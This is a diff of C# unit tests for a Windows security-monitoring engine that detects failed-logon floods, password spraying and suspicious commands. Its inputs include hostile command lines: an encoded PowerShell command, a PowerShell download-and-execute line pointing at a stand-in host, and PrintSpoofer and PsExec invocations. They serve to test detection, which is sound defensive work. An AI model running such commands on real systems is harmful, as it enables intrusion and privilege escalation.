@@ -42,6 +42,82 @@ namespace LogAnalyzer.UI.Tests
             Assert.Null(e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", 30, host: "WS-02")));
         }
 
+        /// <summary>The count is the one of the last ten minutes, also after the station wrote one event with its clock a year ahead.</summary>
+        [Fact]
+        public void A_failure_leaves_the_count_with_its_time_and_a_wrong_clock_does_not_keep_it_there()
+        {
+            var e = new LiveSecurityMonitoringEngine();
+            const int day = 24 * 60;
+            Assert.Null(e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", 365 * day)));
+            for (int i = 0; i < 8; i++) Assert.Null(e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", i * day)));
+            for (int i = 0; i < 4; i++) Assert.Null(e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", 20 * day + i)));
+            Assert.Contains("a primit 5 autentificări eșuate", e.EvaluateLiveEvent(Failed("ION", "10.0.0.5", 20 * day + 4))!.Explanation);
+            Assert.Null(e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", 20 * day + 12)));   // minutes 2, 3, 4 and 12
+            Assert.Contains("a primit 5 autentificări eșuate", e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", 20 * day + 12))!.Explanation);
+            for (int i = 0; i < 9; i++) Assert.Null(e.EvaluateLiveEvent(Failed("cont" + i, "10.0.0.7", 0)));
+            for (int i = 9; i < 18; i++) Assert.Null(e.EvaluateLiveEvent(Failed("cont" + i, "10.0.0.7", 11)));
+            Assert.Contains("10 conturi diferite", e.EvaluateLiveEvent(Failed("cont18", "10.0.0.7", 11))!.Explanation);
+        }
+
+        /// <summary>Events may come late (forwarded from another log), or a little out of order: the late ones neither hide an attack that goes on nor stay in its count.</summary>
+        [Fact]
+        public void Failures_that_come_late_neither_hide_the_ones_of_now_nor_are_counted_among_them()
+        {
+            var e = new LiveSecurityMonitoringEngine();
+            for (int i = 0; i < 4; i++)
+            {
+                Assert.Null(e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", 100 + i)));
+                Assert.Null(e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", i)));
+            }
+            Assert.Contains("a primit 5 autentificări eșuate", e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", 104))!.Explanation);
+            Assert.Contains("a primit 5 autentificări eșuate", e.EvaluateLiveEvent(Failed("ion", "10.0.0.5", 4))!.Explanation);
+            foreach (var minute in new[] { 9, 9, 1, 12, 12 }) Assert.Null(e.EvaluateLiveEvent(Failed("ana", "10.0.0.6", minute)));   // the one of minute 1 is no longer in the last ten
+            Assert.Contains("a primit 5 autentificări eșuate", e.EvaluateLiveEvent(Failed("ana", "10.0.0.6", 11))!.Explanation);
+        }
+
+        /// <summary>An attack brings hundreds of failed logons a second, and they are judged between two refreshes of the window: each costs the same, however many came before it.</summary>
+        [Fact]
+        public void A_flood_of_failed_logons_does_not_slow_the_live_rules_down()
+        {
+            static string Last(int count, Func<int, string> user, Func<int, string> ip)
+            {
+                var (rules, throttle, last) = (new LiveSecurityMonitoringEngine(), new LiveAlertThrottle(), "");
+                for (int i = 0; i < count; i++)
+                {
+                    var e = Failed(user(i), ip(i), 0);
+                    e.TimeCreated = T0.AddMilliseconds(5 * i);   // all of them inside the window of ten minutes
+                    if (rules.EvaluateLiveEvent(e) is not { } alert) continue;
+                    throttle.Admit(alert, e);
+                    last = alert.Explanation;
+                }
+                return last;
+            }
+            static double Seconds(int count, int times)
+            {
+                var watch = LogAnalyzer.Testing.WorkClock.StartNew();
+                for (int run = 0; run < times; run++)
+                {
+                    Last(count, _ => "ion", _ => "10.0.0.5");
+                    Last(count, i => "cont" + i, _ => "10.0.0.5");
+                    Last(count, i => "cont" + i, i => $"10.{i / 250}.0.{i % 250}");
+                }
+                return watch.Elapsed.TotalSeconds;
+            }
+            const int count = 20_000;
+            Assert.Contains("a primit 20.000 de autentificări eșuate", Last(count, _ => "ion", _ => "10.0.0.5"));
+            Assert.Contains("20.000 de conturi diferite", Last(count, i => "cont" + i, _ => "10.0.0.5"));
+            Assert.Equal("", Last(count, i => "cont" + i, i => $"10.{i / 250}.0.{i % 250}"));
+            // growth, not seconds: the same number of events, in four parts and in one, a moment apart. Each costs the same: the two take as long. With work that grows with the
+            // square of the events the whole takes four times as long, in every round; the tests that run beside this one can slow a round down, not all of them
+            var rounds = new List<double>();
+            while (rounds.Count < 6 && (rounds.Count == 0 || rounds.Min() >= 2))
+            {
+                var inFour = Seconds(count / 4, 4);
+                rounds.Add(Seconds(count, 1) / inFour);
+            }
+            Assert.True(rounds.Min() < 2, $"{count} events in one run cost, against the same events in four runs: {string.Join(", ", rounds.Select(r => r.ToString("0.0")))} times as much");
+        }
+
         [Fact]
         public void Ten_accounts_from_one_source_is_password_spraying_nine_is_not()
         {
@@ -60,6 +136,21 @@ namespace LogAnalyzer.UI.Tests
         public void A_bare_keyword_or_normal_administration_raises_nothing(string text) =>
             Assert.Null(new LiveSecurityMonitoringEngine().EvaluateLiveEvent(Cmd(text)));
 
+        [Fact]
+        public void Windows_own_special_privilege_logon_and_an_ordinary_keyboard_raise_nothing()
+        {
+            // lab VM 2026-11-06: every 4672 for SYSTEM lists SeImpersonatePrivilege and raised a CRITICAL "Potato" alert at start-up
+            var special = new ParsedEvent
+            {
+                EventId = 4672, MachineName = "WS-01", TimeCreated = T0,
+                Message = "Special privileges assigned to new logon.\r\n\r\nSubject:\r\n\tSecurity ID:\t\tSYSTEM\r\n\tAccount Name:\t\tSYSTEM\r\n\tAccount Domain:\t\tNT AUTHORITY\r\n\r\nPrivileges:\t\tSeAssignPrimaryTokenPrivilege\r\n\t\t\tSeTcbPrivilege\r\n\t\t\tSeImpersonatePrivilege\r\n\t\t\tSeDelegateSessionUserImpersonatePrivilege",
+            };
+            Assert.Null(new LiveSecurityMonitoringEngine().EvaluateLiveEvent(special));
+            var keyboard = new ParsedEvent { EventId = 112, MachineName = "WS-01", TimeCreated = T0, Message = "Device HID\\VID_045E&PID_07B2&MI_00\\7&1a2b (HID Keyboard Device) was configured." };
+            Assert.Null(new LiveSecurityMonitoringEngine().EvaluateLiveEvent(keyboard));
+            Assert.Equal("T1134.001", new LiveSecurityMonitoringEngine().EvaluateLiveEvent(Cmd(@"C:\Users\Public\PrintSpoofer64.exe -i -c cmd"))!.MitreTechniqueId);
+        }
+
         [Theory]
         [InlineData("powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA", "T1059.001")]
         [InlineData("powershell -c \"IEX (New-Object Net.WebClient).DownloadString('http://x/a')\"", "T1059.001")]
@@ -75,16 +166,21 @@ namespace LogAnalyzer.UI.Tests
         public void No_live_alert_carries_a_combined_or_invented_technique()
         {
             var e = new LiveSecurityMonitoringEngine();
-            foreach (var text in new[] { "rtcore64.sys loaded", "rubber ducky payload", "lumma stealer", "rowhammer", "fansmitter acoustic" })
+            foreach (var ev in new[] { WindowsEvents.DriverLoaded(@"C:\Users\Public\RTCore64.sys"), Cmd("PsExec.exe \\\\LAB-WS02 cmd"), WindowsEvents.ServiceInstalled("x", @"C:\Users\Public\x.exe") })
             {
-                var a = e.EvaluateLiveEvent(Cmd(text));
+                var a = e.EvaluateLiveEvent(ev);
                 Assert.NotNull(a);
-                Assert.DoesNotContain("/", a!.MitreTechniqueId ?? "");
-                Assert.DoesNotContain(" ", a.MitreTechniqueId ?? "");
+                Assert.Matches(@"^T\d{4}(\.\d{3})?$", a!.MitreTechniqueId);
             }
-            Assert.Equal("", e.EvaluateLiveEvent(Cmd("rowhammer"))!.MitreTechniqueId);
-            Assert.Contains("NEVERIFICAT", e.EvaluateLiveEvent(Cmd("rowhammer"))!.Title);
         }
+
+        [Theory]
+        [InlineData("rtcore64.sys loaded")]
+        [InlineData("rubber ducky payload")]
+        [InlineData("lumma stealer")]
+        [InlineData("rowhammer")]
+        [InlineData("fansmitter acoustic")]
+        public void A_word_in_a_command_is_not_an_alert(string text) => Assert.Null(new LiveSecurityMonitoringEngine().EvaluateLiveEvent(Cmd(text)));
 
         [Fact]
         public void The_same_alert_on_the_same_station_is_shown_once_and_its_repeats_are_kept_on_it()
